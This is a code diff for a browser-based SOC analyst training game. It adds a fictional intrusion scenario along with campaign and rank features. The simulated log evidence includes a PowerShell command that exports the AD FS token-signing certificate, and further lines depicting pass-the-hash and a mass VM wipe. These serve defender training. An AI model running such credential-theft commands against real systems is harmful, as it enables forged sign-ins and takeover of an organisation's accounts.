+  'user:a.morgan':['Alex Morgan · Network engineer',40],
+  'user:k.lee':['Karen Lee · Legal ops',40],
+  'ip:45.155.205.99':['External · VPS · seen in Aug (one beacon)',0],
+  'ip:194.26.192.64':['External · VPS · no history',0]
+ },
+ alias:{'10.20.20.5':'host:NAS-01','10.20.0.40':'host:ADFS-01','10.60.1.2':'host:HV-MGMT'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2900: a.morgan NAS-01 firmware update 23:30.`],
+  [1,'ITSM',R`LGL-17: k.lee e-discovery export of 6 executive mailboxes for litigation hold, 02:00, via Purview.`],
+  [1.5,'Intel',R`retro-hunt: 45.155.205.99 seen once on Aug 14 from NAS-01 (closed as noise at the time).`],
+  [2,'Policy',R`ga.breakglass is for emergencies only. Any use pages the CISO.`]
+ ],
+ noise:[
+  {id:'n20a',t:22,sev:'Medium',src:'Infrastructure',title:'NAS firmware updated and rebooted',
+   desc:'The NAS restarted after a firmware change.',
+   ev:[[22,'NAS-01',R`firmware 5.1.2 → 5.1.4 by=a.morgan ref=CHG-2900 reboot=ok`,1]],
+   hint:'',
+   explain:'False positive. A scheduled update. But note: implants on appliances often survive firmware updates.'},
+  {id:'n20b',t:124,sev:'Medium',src:'Cloud',title:'Bulk mailbox export of executive mailboxes',
+   desc:'Six executive mailboxes were exported in bulk.',
+   ev:[[124,'Purview',R`ediscovery export case=LGL-17 mailboxes=6 by=k.lee tool=Purview destination=Harborline legal storage`,1]],
+   hint:'',
+   explain:'False positive. A legal hold export by legal ops, through Purview, stored internally. Compare it with MailSync360.'},
+  {id:'n20c',t:170,sev:'Low',src:'Identity',title:'AD FS service restarted',
+   desc:'The AD FS service restarted.',
+   ev:[[170,'Win 7036',R`host=ADFS-01 service=adfssrv state=running after Windows Update reboot (scheduled)`,1]],
+   hint:'',explain:'False positive. The patch-cycle reboot.'},
+  {id:'n20d',t:268,sev:'Low',src:'Cloud',title:'Conditional access report-only hit',
+   desc:'A report-only policy would have blocked a sign-in.',
+   ev:[[268,'Entra ID',R`CA report-only policy="Block legacy auth" would_block user=scanner@harborline.com app=SMTP (known MFP)`,1]],
+   hint:'',explain:'False positive. A multifunction printer using SMTP auth.'}
+ ],
+ chains:[
+  {name:'Main intrusion: dormant implant → Golden SAML → destruction', main:true, delay:{ent:'ip:45.155.205.99',mins:25},
+   steps:[
+    {id:'n20c1',t:12,stage:'Dormant implant wakes',sev:'Low',src:'Network',title:'NAS beaconing to an IP seen once in August',
+     desc:'NAS-01, which has no EDR, connected out to an IP from an old retro-hunt.',
+     req:[],adds:['host:NAS-01','ip:45.155.205.99'],
+     ev:[[0,'Firewall',R`src=NAS-01 dst=45.155.205.99:443 bytes=4KB interval=30m (same IP as Aug 14)`,1]],
+     hint:'',
+     explain:'Real attack. The August "noise" was real. Isolate NAS-01 and block the IP.'},
+    {id:'n20c2',t:44,stage:'Lateral movement',sev:'Medium',src:'Identity',title:'Backup service account used from the NAS',
+     desc:'svc_backup authenticated over SMB from NAS-01, which it never does.',
+     req:['host:NAS-01'],adds:['user:svc_backup'],
+     ev:[[0,'Win 4624',R`host=ADFS-01 type=3 account=svc_backup src=10.20.20.5 auth=NTLM (pass-the-hash)`,1]],
+     hint:'',
+     explain:'Real attack. Pass-the-hash from the NAS, straight to the AD FS server. Disable svc_backup.'},
+    {id:'n20c3',t:86,stage:'Golden SAML (cert theft)',sev:'Critical',src:'EDR',title:'AD FS token-signing certificate exported',
+     desc:'The AD FS configuration database was read, and the DKM key was pulled from AD.',
+     req:['user:svc_backup'],adds:['host:ADFS-01','key:adfs-signing-cert'],
+     ev:[[0,'Sysmon 1',R`host=ADFS-01 user=svc_backup image=powershell.exe cmd="Export-AADIntADFSSigningCertificate" exported=adfs-signing-cert`,1],[0.5,'LDAP',R`query CN=ADFS,CN=Microsoft,CN=Program Data thumbnailPhoto (DKM key) src=10.20.0.40`,1]],
+     hint:'',
+     explain:'Real attack. With this certificate the attacker can sign in to the cloud as anyone. Revoke (rotate) adfs-signing-cert and isolate ADFS-01.'},
+    {id:'n20c4',t:132,stage:'Cloud admin (forged token)',sev:'Critical',src:'Identity',title:'Break-glass Global Admin signed in with no AD FS logon event',
+     desc:'ga.breakglass authenticated with a federated token that AD FS never issued.',
+     req:['key:adfs-signing-cert'],adds:['user:ga.breakglass','ip:194.26.192.64'],
+     ev:[[0,'Entra ID',R`signin user=ga.breakglass auth=federated SAML issuer=ADFS-01 src=194.26.192.64 (no matching ADFS 1200 event)`,1]],
+     hint:'',
+     explain:'Real attack. A forged SAML token. Disable ga.breakglass, rotate the cert and block the IP.'},
+    {id:'n20c5',t:178,stage:'Collection (mail)',sev:'High',src:'Cloud',title:'Unverified mail app consented by the break-glass admin',
+     desc:'MailSync360 got tenant-wide Mail.Read and is pulling executive mailboxes.',
+     req:[['user:ga.breakglass','key:adfs-signing-cert']],adds:['vendor:MailSync360'],
+     ev:[[0,'Entra ID',R`audit consent app=MailSync360 scope=Mail.Read (all users) by=ga.breakglass`,1],[1,'Graph',R`app=MailSync360 mailboxes=CEO,CFO,GC messages=91,000 src=194.26.192.64`,1]],
+     hint:'',
+     explain:'Real attack. Compare it with the LGL-17 Purview export. Suspend MailSync360.'},
+    {id:'n20c6',t:226,stage:'Control plane',sev:'Critical',src:'Infrastructure',title:'Hypervisor management login with svc_backup',
+     desc:'svc_backup (a hypervisor backup role) logged in to HV-MGMT and enabled SSH.',
+     req:['user:svc_backup'],adds:['host:HV-MGMT'],
+     ev:[[0,'HV-MGMT',R`host=HV-MGMT login user=svc_backup src=10.20.20.5 role=admin; ssh enabled`,1]],
+     hint:'',
+     explain:'Real attack. They\u2019re heading for the off switch. Isolate HV-MGMT.'},
+    {id:'n20c7',t:276,stage:'Destruction + leak',sev:'Critical',src:'Infrastructure',title:'Mass VM wipe and leak-site countdown',fatal:true,
+     desc:'VMs are being destroyed and executive email is posted.',
+     req:[['host:HV-MGMT','user:ga.breakglass']],adds:[],
+     ev:[[0,'HV-MGMT',R`vm destroy count=212 by=svc_backup`,1]],
+     hint:'',explain:'They cashed out.',
+     lose:'In August an alert on NAS-01 got closed as noise. Tonight that actor rotated through everything this month taught you: pass-the-hash, Golden SAML, a rogue OAuth app and a hypervisor wipe. Harborline goes dark.'}
+   ]},
+  {name:'Side incident: insider-style sabotage of logging', main:false,
+   steps:[
+    {id:'n20s1',t:150,stage:'Evidence destruction',sev:'High',src:'Cloud',title:'Audit log retention reduced to 1 day',
+     desc:'The break-glass admin shortened unified audit log retention.',
+     req:['user:ga.breakglass'],adds:[],
+     ev:[[0,'Entra ID',R`audit policy change UnifiedAuditLog retention=1d by=ga.breakglass src=194.26.192.64`,1]],
+     hint:'',
+     explain:'Real attack. Covering their tracks. Disable ga.breakglass.'}
+   ]}
+ ]
 }
 ];
 
@@ -829,9 +2407,17 @@ const KIND = {
  domain:{name:'Domain',pl:'Domains',on:'Allowed',off:'Blocked',act:'Block domain',undo:'Unblock',verb:'block'},
  key:{name:'Credential',pl:'Credentials',on:'Valid',off:'Revoked',act:'Revoke credential',undo:'Reissue',verb:'revoke'},
  vendor:{name:'Third-party access',pl:'Third-party access',on:'Connected',off:'Suspended',act:'Suspend access',undo:'Restore access',verb:'suspend'},
+ rule:{name:'Firewall / SIEM rule',pl:'Rules',on:'Active',off:'Disabled',act:'Disable rule',undo:'Re-enable rule',verb:'disable-rule'},
  device:{name:'OT device',pl:'OT devices',on:'Remote control',off:'Local only',act:'Lock to local control',undo:'Restore remote control',verb:'lock'}
 };
-const RANKS = ['Tier 1 Analyst (probation)','Tier 1 Analyst','Tier 2 Analyst','Threat Hunter','SOC Lead'];
+const WEEKS = [
+ {n:1,name:'Orientation',desc:'Five nights, five real-world attack chains. Learn the desk.'},
+ {n:2,name:'Identity Crisis',desc:'No malware. Tokens, consent, phone calls and insiders.'},
+ {n:3,name:'Iron & Wire',desc:'Firewalls, forgotten servers, drivers and webshells. The metal fights back.'},
+ {n:4,name:'Hell Week',desc:'No senior analyst, so no hints. Multiple intrusions, blinded tools, and the actor who\u2019s been here all along.'}
+];
+const RANKS = [[0,'Tier 1 Analyst (probation)'],[2,'Tier 1 Analyst'],[5,'Tier 2 Analyst'],[8,'Senior Analyst'],[11,'Incident Responder'],[14,'Threat Hunter'],[17,'SOC Lead'],[20,'Hell Month Survivor']];
+const rankFor = n => RANKS.filter(r=>n>=r[0]).pop()[1];
 const SEV = {Critical:0,High:1,Medium:2,Low:3};
 const SHIFT = 360, SLA = 20, TICK = 250, SPM = 1.5;
 
@@ -895,7 +2481,7 @@ function refresh(force){
 }
 
 function process(){
- for (const n of SC.noise){ if (!S.noiseFired.has(n.id) && n.t <= S.now){ S.noiseFired.add(n.id); addAlert(n,'fp',n.t,S.noiseEv[n.id].filter(e=>e.trig)); } }
+ for (const n of SC.noise){ if (!S.noiseFired.has(n.id) && n.t <= S.now){ S.noiseFired.add(n.id); addAlert(n,n.truth||'fp',n.t,S.noiseEv[n.id].filter(e=>e.trig)); } }
  for (const ch of S.chains){
   while (!ch.stopped && ch.ptr < ch.def.steps.length){
    const st = ch.def.steps[ch.ptr], due = st.t + ch.delay;
@@ -999,30 +2585,33 @@ function computeScore(){
 function renderMenu(){
  stopLoop(); S = null;
  const done = SCN.filter(s=>PROG.best[s.id] && 'SABC'.includes(PROG.best[s.id].grade)).length;
+ const total = SCN.reduce((t,s)=>t+(PROG.best[s.id]?PROG.best[s.id].score:0),0);
+ const card = s => { const locked = s.num > PROG.unlocked; const b = PROG.best[s.id];
+    return `<button class="night ${locked?'locked':''} ${s.week===4?'hell':''}" data-act="${locked?'':'brief'}" data-id="${s.id}">
+     <div class="nn">NIGHT ${s.num}</div><div class="nt">${esc(s.name)}</div><div class="ng">${esc(s.tag)}</div>
+     ${b?`<div class="best g-${b.grade}">${b.grade}<small>${b.score}</small></div>`:''}
+     ${locked?`<div class="lock">🔒 Finish night ${s.num-1} to unlock</div>`:''}</button>`; };
  app.innerHTML = `<div class="scr menu">
   <div class="hero"><div class="eyebrow">HARBORLINE FREIGHT · SECURITY OPERATIONS</div>
    <h1>KILL<span>CHAIN</span></h1>
-   <p class="sub">A night-shift SOC analyst sim. Triage the noise, pivot through the logs, and break the attacker\u2019s chain before it reaches the crown jewels.</p></div>
-  <div class="rank"><span>Rank</span><b>${RANKS[Math.min(done,RANKS.length-1)]}</b></div>
-  <div class="nights">${SCN.map(s=>{ const locked = s.num > PROG.unlocked; const b = PROG.best[s.id];
-    return `<button class="night ${locked?'locked':''}" data-act="${locked?'':'brief'}" data-id="${s.id}">
-     <div class="nn">NIGHT ${s.num}</div><div class="nt">${esc(s.name)}</div><div class="ng">${esc(s.tag)}</div>
-     ${b?`<div class="best g-${b.grade}">${b.grade}<small>${b.score}</small></div>`:''}
-     ${locked?`<div class="lock">🔒 Finish night ${s.num-1} to unlock</div>`:''}</button>`; }).join('')}</div>
-  <p class="foot">Harborline Freight and everyone in it are fictional. Each night\u2019s attack chain is modeled on real incidents from October–November 2026.${STORAGE_OK?'':' (Progress can\u2019t be saved in this browser, so every night is unlocked.)'}</p></div>`;
+   <p class="sub">Hell Month: four weeks of night shifts on the SOC desk. Triage the noise, pivot through the logs, and break the attacker’s chain before it reaches the crown jewels.</p></div>
+  <div class="rank"><span>Rank</span><b>${rankFor(done)}</b><span class="grow"></span><span>${done}/${SCN.length} cleared · ${total} pts</span></div>
+  ${WEEKS.map(w=>{ const ns = SCN.filter(s=>s.week===w.n); const wd = ns.filter(s=>PROG.best[s.id]).length;
+    return `<div class="week ${w.n===4?'hell':''}"><div class="wk"><b>WEEK ${w.n} · ${esc(w.name).toUpperCase()}</b><span>${wd}/${ns.length}</span></div><p class="wd">${esc(w.desc)}</p></div><div class="nights">${ns.map(card).join('')}</div>`; }).join('')}
+  <p class="foot">Harborline Freight and everyone in it are fictional. The attack chains are modeled on real incidents and published attacker tradecraft.${STORAGE_OK?'':' (Progress can’t be saved in this browser, so every night is unlocked.)'}</p></div>`;
 }
 function renderBrief(id){
  stopLoop(); S = null;
  const s = SCN.find(x=>x.id===id);
  app.innerHTML = `<div class="scr brief"><button class="back" data-act="menu">‹ All nights</button>
-  <div class="nn">NIGHT ${s.num} · SHIFT 23:00–05:00</div><h2>${esc(s.name)}</h2><p class="lead">${esc(s.brief)}</p>
+  <div class="nn">WEEK ${s.week} · NIGHT ${s.num} · SHIFT 23:00–05:00</div><h2>${esc(s.name)}</h2><p class="lead">${esc(s.brief)}</p>
   <div class="card"><h4>Threat intel & handover</h4><ul>${s.intel.map(i=>`<li>${esc(i)}</li>`).join('')}</ul></div>
   <details class="card" ${s.num===1?'open':''}><summary>How to play</summary><ol>${HOWTO.map(h=>`<li>${h}</li>`).join('')}</ol></details>
   <div class="based"><b>Based on:</b> ${esc(s.based)}</div>
   <button class="primary" data-act="start" data-id="${s.id}">Start shift</button></div>`;
 }
 function renderGame(){
- app.innerHTML = `<header class="top"><div class="brand"><b>KILL CHAIN</b><span>Night ${SC.num} · ${esc(SC.name)}</span></div><div class="clk" id="clk">${clock(S.now)}</div><div class="spd" id="spd"></div></header>
+ app.innerHTML = `<header class="top"><div class="brand"><b>KILL CHAIN</b><span>W${SC.week} · Night ${SC.num} · ${esc(SC.name)}</span></div><div class="clk" id="clk">${clock(S.now)}</div><div class="spd" id="spd"></div></header>
   <div class="strip" id="strip"></div><main id="view"></main><nav class="tabs" id="tabs"></nav>
   <div id="sheet" class="sheet hidden"></div><div id="toast"></div><div id="dlg"></div>`;
  renderSpeed();
@@ -1091,6 +2680,7 @@ function alertBody(id){
   <p class="desc">${esc(d.desc)}</p><h4>Evidence</h4>${ev.map(evHTML).join('')}
   <h4>Entities <small>tap to pivot and contain</small></h4><div class="chips">${ents.map(chip).join('')}</div>`;
  if (a.hinted) h += `<div class="hint"><b>Senior analyst:</b> ${esc(d.hint)}</div>`;
+ else if (!S.over && SC.week===4) h += `<p class="mu small" style="margin-top:14px;text-align:center">Hell Week: the senior analyst is out, so you\u2019re on your own.</p>`;
  else if (!S.over) h += `<button class="ghost" data-act="hint" data-id="${id}">Ask the senior analyst for a hint<small>−50</small></button>`;
  if (S.over){ h += `<div class="hint" style="border-color:var(--bd);background:var(--p2)"><b style="color:${a.truth==='tp'?'var(--rd)':'var(--ac)'}">${a.truth==='tp'?'Real attack':'False positive'}.</b> ${esc(d.explain)}</div>`; }
  else if (a.status==='open') h += `<div class="verdict"><button class="mal" data-act="verdict" data-id="${id}" data-v="mal">Malicious</button><button class="ben" data-act="verdict" data-id="${id}" data-v="benign">Benign</button></div><p class="mu small">Closing records your call. To contain, open the entities above.</p>`;
@@ -1138,7 +2728,8 @@ function renderDebrief(){
   <h4>Alert review</h4>${reviews || '<p class="mu small">No alerts fired.</p>'}
   <div class="based"><b>Based on:</b> ${esc(SC.based)}</div>
   <div class="row">
-   ${next?`<button class="primary" data-act="brief" data-id="${next.id}">Night ${next.num}: ${esc(next.name)} →</button>`:`<div class="card" style="text-align:center"><b>All four nights cleared.</b><p class="mu small" style="margin-top:6px">Replay any night for a higher grade. S needs fast, clean containment with no collateral damage.</p></div>`}
+   ${(!next||next.week!==SC.week)?`<div class="card weekdone ${SC.week===4?'hell':''}" style="text-align:center"><b>${next?`Week ${SC.week} complete: ${esc(WEEKS[SC.week-1].name)}`:'Hell Month complete. You survived.'}</b><p class="mu small" style="margin-top:6px">${next?`Up next: Week ${next.week}, ${esc(WEEKS[next.week-1].name)}. ${esc(WEEKS[next.week-1].desc)}`:'All 20 nights done. Replay any night for a higher grade. S needs fast, clean containment with no collateral damage.'}</p></div>`:''}
+   ${next?`<button class="primary" data-act="brief" data-id="${next.id}">Night ${next.num}: ${esc(next.name)} →</button>`:''}
    <button class="primary alt" data-act="start" data-id="${SC.id}">Replay night ${SC.num}</button>
    <button class="ghost" data-act="menu">All nights</button></div></div>`;
 }
